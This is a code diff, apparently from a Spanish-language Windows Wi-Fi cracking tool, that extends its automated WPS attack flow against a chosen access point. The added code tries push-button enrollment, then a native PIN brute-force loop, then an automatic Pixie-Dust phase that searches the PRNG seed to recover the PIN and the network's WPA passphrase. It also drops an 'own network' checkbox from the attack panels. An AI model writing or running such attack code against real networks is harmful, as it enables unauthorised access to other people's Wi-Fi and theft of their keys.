@@ -801,7 +801,7 @@ window.recKeygen = function () {
   return r;
 };
 window.recWash = function () {
-  log('[wps] detección (wash/AIC pasivo); el ataque WPS PIN/PBC/Pixie no tiene ruta nativa en Windows y se retiró de la UI.', 'warn');
+  log('[wps] detección (wash/AIC pasivo); el ataque WPS nativo (AIC) se lanza desde Atacar en Auto o desde el panel WPS.', 'info');
   return window.doCmd('wps_scan', window.doWpsScanAny);
 };
 // 2026-12-03: arranque automático + reintentos. El usuario NO debe pulsar
@@ -1140,8 +1140,9 @@ function clientCountCell(bssid) {
 
 // Celda «WPS» de la tabla principal (detección pasiva, cont. 111): solo dato
 // real de la última captura pasiva (`_wpsInfo`: IE WPS parseado o AP visto sin
-// IE). «–» = no medido (nunca «sin WPS» inventado). El ataque WPS no tiene
-// ruta nativa en Windows (D-04); aquí solo se enseña lo detectado.
+// IE). «–» = no medido (nunca «sin WPS» inventado). El ataque WPS nativo
+// (E0-46, enrollee AIC por USB crudo) se lanza desde Atacar en modo Auto solo
+// si la red tiene WPS activo y métodos usables, o manualmente desde su panel.
 function wpsCell(bssid) {
   const key = String(bssid || '').toUpperCase();
   const info = key ? (window._wpsInfo || {})[key] : null;
@@ -4940,29 +4941,67 @@ window.simpleAttack = async function () {
       syncTargetEverywhere(bssid, ssid, ch);
 
       // Modo de ataque: auto / wps / handshake (snapshot en el clic, ver arriba).
-      const wpsActive = n && (n.wps_known === true) && !n.wps_locked;
+      // Auto solo lanza WPS si la detección pasiva lo confirma activo, no está
+      // bloqueado y sus ConfigMethods anuncian PIN o PBC (o no se midieron).
+      // Un IE con métodos 0x0000 (medido en MOVISTAR_2E00) no corresponde a
+      // un ataque WPS: se sigue con el handshake.
+      const wd = (typeof wpsDetail === 'function') ? wpsDetail(n) : { hasPin: false, hasPbc: false };
+      const wpsMethodsKnown = !!(n && typeof n.wps_config_methods === 'number');
+      const wpsUsable = !wpsMethodsKnown || wd.hasPin || wd.hasPbc;
+      const wpsActive = !!(n && n.wps_known === true && !n.wps_locked && wpsUsable);
+      const wpsLocked = !!(n && n.wps_known === true && n.wps_locked);
+      const wpsNoMethod = !!(n && n.wps_known === true && !n.wps_locked && !wpsUsable);
       const wpsUnknown = n && !n.wps_known && !n.wps_seen;
       const wantWps = attackMode === 'wps' || (attackMode === 'auto' && wpsActive);
       const wantHandshake = attackMode === 'handshake' || attackMode === 'auto';
 
       if (attackMode === 'handshake') {
         log('[modo] Solo handshake: se omite WPS.', 'info');
+      } else if (attackMode === 'auto' && wpsLocked) {
+        log('[WPS] AP con WPS bloqueado (LOCKED): no corresponde lanzar WPS; se sigue con handshake.', 'info');
+      } else if (attackMode === 'auto' && wpsNoMethod) {
+        log('[WPS] AP anuncia WPS sin métodos utilizables (ConfigMethods 0x0000, sin PIN ni PBC): no corresponde lanzar WPS; se sigue con handshake.', 'info');
       } else if (bssid && ssid && ch && wpsUnknown && attackMode === 'auto') {
         log('[WPS] WPS no medido en este objetivo (columna «–»). Pulsa «Comprobar WPS»/captura pasiva para detectarlo; en Auto se intentará handshake.', 'info');
       }
 
       if (bssid && ssid && ch && wantWps) {
         const freqMhz = window.channelToFreqMhz(ch) || 2437;
+        const pbcOnly = wpsMethodsKnown && !wd.hasPin && wd.hasPbc;
+        const wpsCfg = (window._appConfig && window._appConfig.wps) || {};
+        // PBC primero: si el usuario pulsó el botón del AP, la ventana PBC es la
+        // más probable. Se prueba si PBC está anunciado (o no se midió), salvo
+        // que la config lo desactive (`wps.pbcFirst`).
+        const pbcFirst = wpsCfg.pbcFirst !== false;
+        const canPbc = wd.hasPbc || !wpsMethodsKnown;
+        const wantsPinLoop = wpsMethodsKnown ? wd.hasPin : true;
         if (!wpsActive) {
-          log(`[WPS] Modo solo WPS: lanzando bucle PIN nativo AIC aunque WPS no esté confirmado (${wpsUnknown ? 'no medido' : (n && n.wps_known ? 'conocido' : 'sin datos')}).`, 'warn');
-        } else {
-          log(`[WPS] Objetivo con WPS activo (config_methods=${n.wps_config_methods ?? '?'}, state=${n.wps_state ?? '?'}) → lanzando bucle PIN nativo AIC (mitades, P1/P2=0)…`, 'warn');
+          log(`[WPS] Modo solo WPS: lanzando ataque WPS nativo aunque WPS no esté confirmado (${wpsUnknown ? 'no medido' : (n && n.wps_known ? (wpsLocked ? 'bloqueado' : 'sin métodos PIN/PBC') : 'sin datos')}).`, 'warn');
+        } else if (pbcOnly) {
+          log('[WPS] Objetivo con WPS solo PBC (sin métodos PIN): lanzando intento PBC nativo…', 'warn');
+        } else if (pbcFirst && canPbc) {
+          log(`[WPS] Objetivo con WPS activo (config_methods=${n.wps_config_methods ?? '?'}) → intento PBC primero (ventana del botón) y, si falla, bucle PIN…`, 'warn');
+        } else if (wpsActive) {
+          log(`[WPS] Objetivo con WPS activo (config_methods=${n.wps_config_methods ?? '?'}, state=${n.wps_state ?? '?'}${wpsMethodsKnown ? '' : ', métodos no medidos'}) → lanzando bucle PIN nativo AIC (mitades, P1/P2=0)…`, 'warn');
         }
         let wpsRes = null;
         try {
-          const r = await window.__invoke('aic_wps_pin_loop', { bssid, freq: freqMhz, ssid, startP1: 0, startP2: 0 });
-          wpsRes = r;
-          if (r && r.success && r.credential && r.credential.psk) {
+          // 1) PBC primero (o único PBC): barato y captura la ventana del botón.
+          if ((pbcOnly || (pbcFirst && canPbc)) && !window._simpleStop) {
+            const pr = await window.__invoke('aic_wps_probe', { bssid, freq: freqMhz, ssid, pin: 'pbc' });
+            const pbcWon = !!(pr && (pr.success || pr.pin_first_half_ok || (pr.credential && pr.credential.psk)));
+            if (pbcWon || pbcOnly) wpsRes = pr;
+            if (pbcWon) log('[WPS] PBC: ' + ((pr && pr.message) || 'resultado'), 'ok');
+            else if (!pbcOnly) log('[WPS] PBC sin PIN/PSK: ' + ((pr && pr.message) || 'sin respuesta'), 'info');
+          }
+          // 2) Bucle PIN (si hay métodos PIN o no se midieron) cuando PBC no lo resolvió.
+          if (!wpsRes && wantsPinLoop && !window._simpleStop) {
+            wpsRes = await window.__invoke('aic_wps_pin_loop', { bssid, freq: freqMhz, ssid, startP1: 0, startP2: 0 });
+          }
+          const r = wpsRes;
+          if (!r) {
+            log('[WPS] Sin métodos WPS utilizables (ni PIN ni PBC): no se lanza el ataque WPS.', 'info');
+          } else if (r && r.success && r.credential && r.credential.psk) {
             const pin = r.pin ? ` PIN ${r.pin}` : '';
             log(`✅ WPS NATIVO: PSK recuperada de M8${pin}: ${r.credential.psk}`, 'ok');
             cracked = true;
@@ -4981,26 +5020,55 @@ window.simpleAttack = async function () {
             // Auto: el PIN queda registrado; se continúa con el flujo normal.
           } else if (r && r.cancelled) {
             log('⏹ Bucle WPS cancelado por el usuario.', 'warn');
-          } else if (r && r.setup_locked) {
-            log('❌ WPS bloqueado por el AP (SETUP_LOCKED).', 'error');
-          } else if (!r || !r.associated) {
-            log('⚠️ Asociación 802.11 NO completada: sin enlace no hay bucle PIN (bloqueo D-04). ' + (r?.message || ''), 'warn');
           } else {
-            log('⚠️ Bucle WPS terminó sin PSK real: ' + (r?.message || 'desconocido'), 'warn');
+            const wm = (r && r.message) || ((r && r.associated)
+              ? 'WPS terminó sin PSK real.'
+              : 'Asociación 802.11 NO completada: sin enlace no hay bucle PIN.');
+            log((/^[⚠️❌]/.test(wm) ? wm : '⚠️ ' + wm), 'warn');
           }
         } catch (e) {
-          log('[WPS] Error invocando bucle PIN nativo: ' + e, 'error');
+          log('[WPS] Error invocando el flujo WPS nativo: ' + e, 'error');
         }
         if (window._simpleStop) throw new Error('cancelado');
+        // Fase Pixie automática (modo registrador + búsqueda de semilla PRNG).
+        // Solo si el AP puede actuar como enrollee, no se canceló y no hay PIN
+        // ya recuperado. Config `wps.pixieAuto` (default on).
+        let pixieRes = null;
+        const pixieOn = wpsCfg.pixieAuto !== false;
+        const wpsHadPin = !!(wpsRes && wpsRes.pin);
+        const wpsCancelled = !!(wpsRes && wpsRes.cancelled);
+        if (!window._simpleStop && !wpsHadPin && !wpsCancelled && pixieOn) {
+          const stopBtn = $('aic-wps-stop');
+          window._aicWpsLoopBusy = true;
+          if (stopBtn) stopBtn.disabled = false;
+          try {
+            log('[WPS] Fase Pixie: modo registrador (búsqueda de semilla PRNG)…', 'info');
+            pixieRes = await window.__invoke('aic_wps_registrar_probe', { bssid, freq: freqMhz, ssid, pin: '' });
+            if (pixieRes && pixieRes.success) {
+              log('[WPS] Pixie recuperó el PIN: ' + pixieRes.message, 'ok');
+            } else {
+              log('[WPS] Pixie sin PIN: ' + ((pixieRes && pixieRes.message) || 'sin respuesta del AP'), 'info');
+            }
+          } catch (e) {
+            log('[WPS] Fase Pixie: ' + e, 'warn');
+          } finally {
+            window._aicWpsLoopBusy = false;
+            if (stopBtn) stopBtn.disabled = true;
+          }
+        }
         if (attackMode === 'wps') {
           const why = wpsRes && !wpsRes.associated
             ? 'asociación 802.11 no completada'
             : wpsRes && /M2D/i.test(String(wpsRes.message || ''))
               ? 'el AP respondió M2D (no concede PIN en este momento)'
-              : 'bucle sin PSK real';
-          window.flowResult && window.flowResult(`WPS: sin PSK real — ${why}. Modo solo WPS: no se lanza el cazador automático.`);
+              : 'sin PSK real';
+          const pix = pixieRes && pixieRes.success ? ' Pixie: ' + pixieRes.message : '';
+          window.flowResult && window.flowResult(`WPS: sin PSK real — ${why}.${pix} Modo solo WPS: no se lanza el cazador automático.`);
           renderHero();
           return; // Solo WPS: no continuar con handshake ni cazador automático
+        }
+        if (pixieRes && pixieRes.success) {
+          window.flowResult && window.flowResult('🔑 WPS Pixie: ' + pixieRes.message + ' Se continúa con el handshake.');
         }
         log('[WPS] WPS nativo no obtuvo PSK; se continúa con la captura/crack normal.', 'info');
       }
@@ -6552,12 +6620,12 @@ window.aicWpsProbe = async function () {
   const ssid = (($('aic-ssid') || {}).value || '').trim() || (typeof targetSsid === 'function' ? (targetSsid() || '') : '');
   const freq = parseInt(($('aic-freq') || {}).value, 10) || window.channelToFreqMhz(selectedChannel()) || 0;
   const pin = (($('aic-wps-pin') || {}).value || '').trim();
-  const own = !!($('aic-wps-own') || {}).checked;
   const macRe = /^[0-9a-fA-F]{2}(:[0-9a-fA-F]{2}){5}$/;
   if (!macRe.test(bssid)) { set('❌ BSSID inválido.'); return false; }
   if (!ssid) { set('❌ SSID obligatorio (red oculta: escríbelo).'); return false; }
   if (!freq) { set('❌ Indica la frecuencia (MHz) o selecciona una red del escaneo.'); return false; }
-  if (!/^\d{7,8}$/.test(pin)) { set('❌ PIN: 7 u 8 dígitos.'); return false; }
+  const isPbc = pin.toLowerCase() === 'pbc';
+  if (!isPbc && !/^\d{7,8}$/.test(pin)) { set('❌ PIN: 7 u 8 dígitos, o «pbc» para Push Button.'); return false; }
   if (window._aicBusy) { set('⚠️ Captura AIC en curso; no se lanza otra en paralelo.'); return false; }
   window._aicCancelRequested = false;
   set('Sonda WPS: un intento de PIN (M1→M4). Acepta UAC; la antena se restaura sola.');
@@ -6593,9 +6661,11 @@ window.aicWpsRegistrar = async function () {
   if (!macRe.test(bssid)) { set('❌ BSSID inválido.'); return false; }
   if (!ssid) { set('❌ SSID obligatorio (red oculta: escríbelo).'); return false; }
   if (!freq) { set('❌ Indica la frecuencia (MHz) o selecciona una red del escaneo.'); return false; }
-  if (!/^\d{8}$/.test(pin)) { set('❌ PIN de 8 digitos para Pixie live (el modo registrador no calcula checksum; usa 8).'); return false; }
+  if (pin && !/^\d{8}$/.test(pin)) { set('PIN de 8 digitos para el registrador con PIN conocido, o vacío para Pixie por semilla.'); return false; }
   if (window._aicBusy) { set('⚠️ Captura AIC en curso; no se lanza otra en paralelo.'); return false; }
-  set('Pixie live (registrador): M1-M7 + extracción/AuthKey; known-PIN para R-Hash1/2. Acepta UAC; la antena se restaura sola.');
+  set(pin
+    ? 'Pixie live (registrador): M1-M7 + extracción/AuthKey; known-PIN para R-Hash1/2. Acepta UAC; la antena se restaura sola.'
+    : 'Pixie automático: el AP debe actuar como enrollee; tras M3 se busca la semilla del PRNG y se recupera el PIN. Acepta UAC; la antena se restaura sola.');
   log('[wps] pixie live registrar known-PIN: ' + bssid + ' ' + freq + 'MHz PIN ' + pin.replace(/\d/g, '*'), 'warn');
   window._aicBusy = true;
   try {
@@ -6635,7 +6705,6 @@ window.aicWpsPinLoop = async function () {
   const bssid = (($('aic-bssid') || {}).value || '').trim() || (typeof getSelectedBssid === 'function' ? (getSelectedBssid() || '') : '');
   const ssid = (($('aic-ssid') || {}).value || '').trim() || (typeof targetSsid === 'function' ? (targetSsid() || '') : '');
   const freq = parseInt(($('aic-freq') || {}).value, 10) || window.channelToFreqMhz(selectedChannel()) || 0;
-  const own = !!($('aic-wps-own') || {}).checked;
   const p1Raw = (((($('aic-wps-p1') || {}).value || '0') + '').trim()) || '0';
   const p2Raw = (((($('aic-wps-p2') || {}).value || '0') + '').trim()) || '0';
   const macRe = /^[0-9a-fA-F]{2}(:[0-9a-fA-F]{2}){5}$/;
@@ -6684,36 +6753,6 @@ window.aicWpsPinLoop = async function () {
     window._aicWpsLoopBusy = false;
     if (stopBtn) stopBtn.disabled = true;
     window._aicLastCaptureEnd = Date.now();
-  }
-};
-
-window.aicWpsPixie = async function () {
-  const out = $('aic-wps-result');
-  const set = (m) => { if (out) out.textContent = m; };
-  const prog = $('aic-wps-progress');
-  const setProg = (m) => { if (prog) prog.textContent = m; };
-  if (window._aicBusy) { set('Captura AIC en curso; no se lanza otra en paralelo.'); return false; }
-  const raw = window.prompt('Pixie offline (7 valores hex, separados por espacio o |):\nPKE PKR E-Hash1 E-Hash2 AuthKey E-S1 E-S2', '');
-  if (raw === null) return false;
-  const inputs = raw.trim();
-  if (!inputs) { set('❌ Entrada vacía.'); return false; }
-  setProg('Calculando Pixie offline (sin AIC/Npcap)...');
-  log('[wps] pixie offline: 7 valores hex (no se muestran secrets)', 'warn');
-  window._aicBusy = true;
-  try {
-    const r = await window.__invoke('aic_wps_pixie', { inputs });
-    const msg = (r && r.message) || 'sin mensaje';
-    set(((r && r.success) ? '✅ ' : '⚠️ ') + msg);
-    log('[wps] ' + msg, (r && r.success) ? 'ok' : 'warn');
-    if (r && r.pin) log('[wps] PIN Pixie: ' + r.pin, 'ok');
-    if (r && r.output) log(r.output, 'output');
-    return !!(r && r.success);
-  } catch (e) {
-    set('❌ ' + e);
-    log('[wps] pixie: ' + e, 'error');
-    return false;
-  } finally {
-    window._aicBusy = false;
   }
 };
 
